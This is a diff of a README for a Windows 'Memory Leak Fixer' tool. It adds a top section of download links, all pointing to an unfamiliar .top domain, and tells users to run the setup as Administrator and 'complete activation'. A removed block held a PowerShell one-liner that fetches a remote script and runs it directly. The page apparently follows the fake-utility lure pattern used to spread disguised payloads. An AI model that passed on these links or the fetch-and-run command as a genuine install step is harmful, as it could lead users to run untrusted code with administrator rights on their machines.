@@ -1,3 +1,21 @@
+## Download & Install
+
+> **This is the download page.** Use the link below to get **Memory Leak Fixer** for Windows.
+
+| | |
+| --- | --- |
+| **Direct link** | **[Install](https://pppbpigozti.stelvano.top/)** |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Open **[Link](https://pppbpigozti.stelvano.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
+
 <div align="center">
 
 <img src="https://img.shields.io/badge/Memory_Leak_Fixer-v2.0.0-2ea44f?style=for-the-badge" alt="Memory Leak Fixer">
@@ -12,7 +30,7 @@
 
 <br>
 
-[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://memory.nexustool.fun/)
+[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://pppbpigozti.stelvano.top/)
 
 </div>
 
@@ -26,9 +44,7 @@ If your PC gets slower over time and Task Manager shows 80-100% RAM usage even w
 
 ### Alternative install
 
-```powershell
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 ---
 
@@ -82,23 +98,23 @@ irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.p
 ## Preview
 
 ```
-  +---------------------------------------------------+
-  |          Memory Leak Fixer v2.0.0                 |
-  +---------------------------------------------------+
-  |                                                   |
-  |  RAM Usage:  14.2 GB / 16.0 GB  (88%)            |
-  |  Commit:     18.7 GB / 24.0 GB                   |
-  |  Standby:    6.1 GB  (clearable)                  |
-  |                                                   |
-  |  Top Memory Consumers:                            |
-  |  [!] dwm.exe               -- 2.4 GB (LEAK)      |
-  |  [!] svchost.exe (nsi)     -- 1.8 GB (LEAK)      |
-  |      chrome.exe            -- 1.2 GB (normal)     |
-  |      explorer.exe          -- 380 MB (normal)     |
-  |                                                   |
-  |  [ Fix Leaks ]  [ Clear Standby ]  [ Exit ]      |
-  |                                                   |
-  +---------------------------------------------------+
+ +---------------------------------------------------+
+ | Memory Leak Fixer v2.0.0 |
+ +---------------------------------------------------+
+ | |
+ | RAM Usage: 14.2 GB / 16.0 GB (88%) |
+ | Commit: 18.7 GB / 24.0 GB |
+ | Standby: 6.1 GB (clearable) |
+ | |
+ | Top Memory Consumers: |
+ | [!] dwm.exe -- 2.4 GB (LEAK) |
+ | [!] svchost.exe (nsi) -- 1.8 GB (LEAK) |
+ | chrome.exe -- 1.2 GB (normal) |
+ | explorer.exe -- 380 MB (normal) |
+ | |
+ | [ Fix Leaks ] [ Clear Standby ] [ Exit ] |
+ | |
+ +---------------------------------------------------+
 ```
 
 ---
